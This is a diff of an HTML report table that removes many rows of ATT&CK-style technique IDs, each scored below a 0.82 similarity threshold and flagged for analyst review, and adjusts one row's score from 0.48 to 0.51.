-              <td>Network Trust Dependencies</td>
-              <td>Reconnaissance</td>
-              <td>0.485</td>
-              <td class="snippet">Below threshold (combined=0.49 &lt; 0.82; BM25=0.08, cos=0.56) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1218.001 compiled html file stealth below threshold (combined=0.48 &lt; 0.82; bm25=0.07, cos=0.56) — flagged for analyst review.">
-              <td><span class="pill review">T1218.001</span></td>
-              <td>Compiled HTML File</td>
-              <td>Stealth</td>
-              <td>0.482</td>
-              <td class="snippet">Below threshold (combined=0.48 &lt; 0.82; BM25=0.07, cos=0.56) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1027.005 indicator removal from tools stealth below threshold (combined=0.48 &lt; 0.82; bm25=0.00, cos=0.56) — flagged for analyst review.">
+            <tr class="review-row capped-row hidden-row" data-search="t1027.005 indicator removal from tools stealth below threshold (combined=0.51 &lt; 0.82; bm25=0.00, cos=0.56) — flagged for analyst review.">
               <td><span class="pill review">T1027.005</span></td>
               <td>Indicator Removal from Tools</td>
               <td>Stealth</td>
-              <td>0.480</td>
-              <td class="snippet">Below threshold (combined=0.48 &lt; 0.82; BM25=0.00, cos=0.56) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1592.002 software reconnaissance below threshold (combined=0.48 &lt; 0.82; bm25=0.08, cos=0.55) — flagged for analyst review.">
-              <td><span class="pill review">T1592.002</span></td>
-              <td>Software</td>
-              <td>Reconnaissance</td>
-              <td>0.476</td>
-              <td class="snippet">Below threshold (combined=0.48 &lt; 0.82; BM25=0.08, cos=0.55) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1498 network denial of service impact below threshold (combined=0.47 &lt; 0.82; bm25=0.00, cos=0.55) — flagged for analyst review.">
-              <td><span class="pill review">T1498</span></td>
-              <td>Network Denial of Service</td>
-              <td>Impact</td>
-              <td>0.471</td>
-              <td class="snippet">Below threshold (combined=0.47 &lt; 0.82; BM25=0.00, cos=0.55) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1218.005 mshta stealth below threshold (combined=0.47 &lt; 0.82; bm25=0.05, cos=0.54) — flagged for analyst review.">
-              <td><span class="pill review">T1218.005</span></td>
-              <td>Mshta</td>
-              <td>Stealth</td>
-              <td>0.469</td>
-              <td class="snippet">Below threshold (combined=0.47 &lt; 0.82; BM25=0.05, cos=0.54) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1036.010 masquerade account name stealth below threshold (combined=0.47 &lt; 0.82; bm25=0.20, cos=0.51) — flagged for analyst review.">
-              <td><span class="pill review">T1036.010</span></td>
-              <td>Masquerade Account Name</td>
-              <td>Stealth</td>
-              <td>0.467</td>
-              <td class="snippet">Below threshold (combined=0.47 &lt; 0.82; BM25=0.20, cos=0.51) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1213.003 code repositories collection below threshold (combined=0.47 &lt; 0.82; bm25=0.06, cos=0.54) — flagged for analyst review.">
-              <td><span class="pill review">T1213.003</span></td>
-              <td>Code Repositories</td>
-              <td>Collection</td>
-              <td>0.465</td>
-              <td class="snippet">Below threshold (combined=0.47 &lt; 0.82; BM25=0.06, cos=0.54) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1699 direct prompt injection execution below threshold (combined=0.46 &lt; 0.82; bm25=0.07, cos=0.53) — flagged for analyst review.">
-              <td><span class="pill review">T1699</span></td>
-              <td>Direct Prompt Injection</td>
-              <td>Execution</td>
-              <td>0.461</td>
-              <td class="snippet">Below threshold (combined=0.46 &lt; 0.82; BM25=0.07, cos=0.53) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1027.008 stripped payloads stealth below threshold (combined=0.46 &lt; 0.82; bm25=0.20, cos=0.51) — flagged for analyst review.">
-              <td><span class="pill review">T1027.008</span></td>
-              <td>Stripped Payloads</td>
-              <td>Stealth</td>
-              <td>0.460</td>
-              <td class="snippet">Below threshold (combined=0.46 &lt; 0.82; BM25=0.20, cos=0.51) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1218.002 control panel stealth below threshold (combined=0.46 &lt; 0.82; bm25=0.00, cos=0.54) — flagged for analyst review.">
-              <td><span class="pill review">T1218.002</span></td>
-              <td>Control Panel</td>
-              <td>Stealth</td>
-              <td>0.459</td>
-              <td class="snippet">Below threshold (combined=0.46 &lt; 0.82; BM25=0.00, cos=0.54) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1218.013 mavinject stealth below threshold (combined=0.46 &lt; 0.82; bm25=0.06, cos=0.52) — flagged for analyst review.">
-              <td><span class="pill review">T1218.013</span></td>
-              <td>Mavinject</td>
-              <td>Stealth</td>
-              <td>0.455</td>
-              <td class="snippet">Below threshold (combined=0.46 &lt; 0.82; BM25=0.06, cos=0.52) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1204.001 malicious link execution below threshold (combined=0.45 &lt; 0.82; bm25=0.00, cos=0.53) — flagged for analyst review.">
-              <td><span class="pill review">T1204.001</span></td>
-              <td>Malicious Link</td>
-              <td>Execution</td>
-              <td>0.454</td>
-              <td class="snippet">Below threshold (combined=0.45 &lt; 0.82; BM25=0.00, cos=0.53) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1574.014 appdomainmanager stealth, execution below threshold (combined=0.44 &lt; 0.82; bm25=0.12, cos=0.50) — flagged for analyst review.">
-              <td><span class="pill review">T1574.014</span></td>
-              <td>AppDomainManager</td>
-              <td>Stealth, Execution</td>
-              <td>0.439</td>
-              <td class="snippet">Below threshold (combined=0.44 &lt; 0.82; BM25=0.12, cos=0.50) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1585.002 email accounts resource development below threshold (combined=0.44 &lt; 0.82; bm25=0.08, cos=0.50) — flagged for analyst review.">
-              <td><span class="pill review">T1585.002</span></td>
-              <td>Email Accounts</td>
-              <td>Resource Development</td>
-              <td>0.438</td>
-              <td class="snippet">Below threshold (combined=0.44 &lt; 0.82; BM25=0.08, cos=0.50) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1091 replication through removable media lateral movement, initial access below threshold (combined=0.44 &lt; 0.82; bm25=0.07, cos=0.45) — flagged for analyst review.">
-              <td><span class="pill review">T1091</span></td>
-              <td>Replication Through Removable Media</td>
-              <td>Lateral Movement, Initial Access</td>
-              <td>0.436</td>
-              <td class="snippet">Below threshold (combined=0.44 &lt; 0.82; BM25=0.07, cos=0.45) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1204 user execution execution below threshold (combined=0.44 &lt; 0.82; bm25=0.04, cos=0.46) — flagged for analyst review.">
-              <td><span class="pill review">T1204</span></td>
-              <td>User Execution</td>
-              <td>Execution</td>
-              <td>0.435</td>
-              <td class="snippet">Below threshold (combined=0.44 &lt; 0.82; BM25=0.04, cos=0.46) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1055.013 process doppelgänging stealth, privilege escalation below threshold (combined=0.43 &lt; 0.82; bm25=0.00, cos=0.50) — flagged for analyst review.">
-              <td><span class="pill review">T1055.013</span></td>
-              <td>Process Doppelgänging</td>
-              <td>Stealth, Privilege Escalation</td>
-              <td>0.429</td>
-              <td class="snippet">Below threshold (combined=0.43 &lt; 0.82; BM25=0.00, cos=0.50) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1505.001 sql stored procedures persistence below threshold (combined=0.43 &lt; 0.82; bm25=0.10, cos=0.49) — flagged for analyst review.">
-              <td><span class="pill review">T1505.001</span></td>
-              <td>SQL Stored Procedures</td>
-              <td>Persistence</td>
-              <td>0.429</td>
-              <td class="snippet">Below threshold (combined=0.43 &lt; 0.82; BM25=0.10, cos=0.49) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1589 gather victim identity information reconnaissance below threshold (combined=0.43 &lt; 0.82; bm25=0.04, cos=0.50) — flagged for analyst review.">
-              <td><span class="pill review">T1589</span></td>
-              <td>Gather Victim Identity Information</td>
-              <td>Reconnaissance</td>
-              <td>0.428</td>
-              <td class="snippet">Below threshold (combined=0.43 &lt; 0.82; BM25=0.04, cos=0.50) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1059 command and scripting interpreter execution below threshold (combined=0.42 &lt; 0.82; bm25=0.01, cos=0.50) — flagged for analyst review.">
-              <td><span class="pill review">T1059</span></td>
-              <td>Command and Scripting Interpreter</td>
-              <td>Execution</td>
-              <td>0.425</td>
-              <td class="snippet">Below threshold (combined=0.42 &lt; 0.82; BM25=0.01, cos=0.50) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1057 process discovery discovery below threshold (combined=0.42 &lt; 0.82; bm25=0.00, cos=0.49) — flagged for analyst review.">
-              <td><span class="pill review">T1057</span></td>
-              <td>Process Discovery</td>
-              <td>Discovery</td>
-              <td>0.420</td>
-              <td class="snippet">Below threshold (combined=0.42 &lt; 0.82; BM25=0.00, cos=0.49) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1124 system time discovery discovery below threshold (combined=0.42 &lt; 0.82; bm25=0.00, cos=0.49) — flagged for analyst review.">
-              <td><span class="pill review">T1124</span></td>
-              <td>System Time Discovery</td>
-              <td>Discovery</td>
-              <td>0.417</td>
-              <td class="snippet">Below threshold (combined=0.42 &lt; 0.82; BM25=0.00, cos=0.49) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1570 lateral tool transfer lateral movement below threshold (combined=0.42 &lt; 0.82; bm25=0.30, cos=0.44) — flagged for analyst review.">
-              <td><span class="pill review">T1570</span></td>
-              <td>Lateral Tool Transfer</td>
-              <td>Lateral Movement</td>
-              <td>0.417</td>
-              <td class="snippet">Below threshold (combined=0.42 &lt; 0.82; BM25=0.30, cos=0.44) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1102.003 one-way communication command and control below threshold (combined=0.41 &lt; 0.82; bm25=0.00, cos=0.49) — flagged for analyst review.">
-              <td><span class="pill review">T1102.003</span></td>
-              <td>One-Way Communication</td>
-              <td>Command And Control</td>
-              <td>0.415</td>
-              <td class="snippet">Below threshold (combined=0.41 &lt; 0.82; BM25=0.00, cos=0.49) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1696 anti-automation evasion stealth below threshold (combined=0.41 &lt; 0.82; bm25=0.00, cos=0.49) — flagged for analyst review.">
-              <td><span class="pill review">T1696</span></td>
-              <td>Anti-Automation Evasion</td>
-              <td>Stealth</td>
-              <td>0.415</td>
-              <td class="snippet">Below threshold (combined=0.41 &lt; 0.82; BM25=0.00, cos=0.49) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1497.003 time based checks stealth, discovery below threshold (combined=0.41 &lt; 0.82; bm25=0.00, cos=0.49) — flagged for analyst review.">
-              <td><span class="pill review">T1497.003</span></td>
-              <td>Time Based Checks</td>
-              <td>Stealth, Discovery</td>
-              <td>0.414</td>
-              <td class="snippet">Below threshold (combined=0.41 &lt; 0.82; BM25=0.00, cos=0.49) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1559.002 dynamic data exchange execution below threshold (combined=0.41 &lt; 0.82; bm25=0.04, cos=0.48) — flagged for analyst review.">
-              <td><span class="pill review">T1559.002</span></td>
-              <td>Dynamic Data Exchange</td>
-              <td>Execution</td>
-              <td>0.411</td>
-              <td class="snippet">Below threshold (combined=0.41 &lt; 0.82; BM25=0.04, cos=0.48) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1106 native api execution below threshold (combined=0.41 &lt; 0.82; bm25=0.00, cos=0.48) — flagged for analyst review.">
-              <td><span class="pill review">T1106</span></td>
-              <td>Native API</td>
-              <td>Execution</td>
-              <td>0.409</td>
-              <td class="snippet">Below threshold (combined=0.41 &lt; 0.82; BM25=0.00, cos=0.48) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1070.010 relocate malware stealth below threshold (combined=0.41 &lt; 0.82; bm25=0.00, cos=0.48) — flagged for analyst review.">
-              <td><span class="pill review">T1070.010</span></td>
-              <td>Relocate Malware</td>
-              <td>Stealth</td>
-              <td>0.409</td>
-              <td class="snippet">Below threshold (combined=0.41 &lt; 0.82; BM25=0.00, cos=0.48) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1189 drive-by compromise initial access below threshold (combined=0.40 &lt; 0.82; bm25=0.05, cos=0.46) — flagged for analyst review.">
-              <td><span class="pill review">T1189</span></td>
-              <td>Drive-by Compromise</td>
-              <td>Initial Access</td>
-              <td>0.399</td>
-              <td class="snippet">Below threshold (combined=0.40 &lt; 0.82; BM25=0.05, cos=0.46) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1027.001 binary padding stealth below threshold (combined=0.40 &lt; 0.82; bm25=0.00, cos=0.47) — flagged for analyst review.">
-              <td><span class="pill review">T1027.001</span></td>
-              <td>Binary Padding</td>
-              <td>Stealth</td>
-              <td>0.398</td>
-              <td class="snippet">Below threshold (combined=0.40 &lt; 0.82; BM25=0.00, cos=0.47) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1591.004 identify roles reconnaissance below threshold (combined=0.40 &lt; 0.82; bm25=0.00, cos=0.47) — flagged for analyst review.">
-              <td><span class="pill review">T1591.004</span></td>
-              <td>Identify Roles</td>
-              <td>Reconnaissance</td>
-              <td>0.398</td>
-              <td class="snippet">Below threshold (combined=0.40 &lt; 0.82; BM25=0.00, cos=0.47) — flagged for analyst review.</td>
-            </tr>
-            
-            <tr class="review-row capped-row hidden-row" data-search="t1559.001 component object model execution below threshold (combined=0.38 &lt; 0.82; bm25=0.03, cos=0.44) — flagged for analyst review.">
-              <td><span class="pill review">T1559.001</span></td>
-              <td>Component Object Model</td>
-              <td>Execution</td>
-              <td>0.378</td>
-              <td class="snippet">Below threshold (combined=0.38 &lt; 0.82; BM25=0.03, cos=0.44) — flagged for analyst review.</td>
+              <td>0.509</td>
+              <td class="snippet">Below threshold (combined=0.51 &lt; 0.82; BM25=0.00, cos=0.56) — flagged for analyst review.</td>
             </tr>
             
           </tbody>
